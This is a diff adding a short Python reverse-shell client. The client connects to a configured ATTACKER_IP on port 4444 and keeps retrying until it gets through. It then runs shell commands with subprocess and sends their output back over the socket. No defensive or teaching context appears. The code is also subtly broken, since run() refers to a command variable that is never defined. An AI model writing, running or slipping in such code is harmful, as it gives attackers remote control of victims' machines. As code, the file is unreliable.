@@ -1,0 +1,45 @@
+import json
+import os
+import socket
+import subprocess
+import time
+
+import config
+
+remote_ip = config.ATTACKER_IP
+
+            
+def send(data):
+    json_text = json.dumps(data)
+    sock.send(json_text.encode('utf-8'))
+    
+def receive():
+    receive_buffer = ''
+    while True:
+        try:
+            receive_buffer += sock.recv(1024).decode('utf-8')
+            return json.loads(receive_buffer)
+        except ValueError:
+            continue
+        
+def run():
+    while True:
+            process = subprocess.Popen(command, shell=True, stdout=subprocess.PIPE,
+                                       stderr=subprocess.PIPE, stdin=subprocess.PIPE,
+                                       universal_newlines=True)
+            if (process.stdout and process.stderr):
+                combined_output = process.stdout.read() + process.stderr.read()
+                send(combined_output)
+
+def server(ip, port):
+    global sock
+    sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    while True:
+        try:
+            sock.connect((ip, port))
+            break
+        except ConnectionRefusedError:
+            time.sleep(5)  # Wait and retry
+            
+server(remote_ip, 4444)
+run()
